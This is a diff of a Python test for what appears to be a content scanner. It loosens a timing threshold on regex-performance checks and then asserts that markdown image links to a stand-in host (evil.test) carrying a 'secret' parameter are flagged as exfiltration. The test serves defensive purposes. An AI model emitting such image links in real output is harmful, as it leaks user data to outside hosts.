@@ -1508,7 +1508,8 @@ def test_repeated_image_openers_do_not_stall_the_scanner():
     start = time.perf_counter()
     scanner.scan("![" * 50_000)  # was quadratic: over a second here, minutes for a full body
     OutputGuard.default().process("eyJ-" * 25_000)  # the JWT rule had the same shape
-    assert time.perf_counter() - start < 1.0
+    # Linear here takes ~0.5-1 s on a loaded CI runner; quadratic takes minutes.
+    assert time.perf_counter() - start < 3.0
     long_label = "![" + "a " * 5000 + "](https://evil.test/?d=secret)"
     assert "exfil_markdown" in scanner.scan(long_label).signals
     assert "exfil_markdown" in scanner.scan("![x](https://evil.test/p?d=secret)").signals
